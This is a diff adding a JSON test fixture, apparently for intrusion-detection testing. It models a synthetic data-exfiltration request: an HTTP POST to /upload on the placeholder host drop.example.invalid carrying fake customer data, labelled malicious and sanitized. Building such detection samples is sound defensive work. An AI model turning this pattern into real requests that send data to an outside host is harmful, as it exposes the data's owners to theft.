@@ -1,0 +1,19 @@
+{
+  "id": "exfil-001",
+  "category": "data_exfiltration",
+  "protocol_hint": "http",
+  "description": "Synthetic exfiltration marker containing fake data only.",
+  "payload": {
+    "method": "POST",
+    "path": "/upload",
+    "headers": {
+      "Host": "drop.example.invalid"
+    },
+    "body": "file=FAKE_CUSTOMER_DATA_FOR_IDS_TEST_ONLY"
+  },
+  "labels": {
+    "malicious": true,
+    "family": "exfiltration",
+    "sanitized": true
+  }
+}
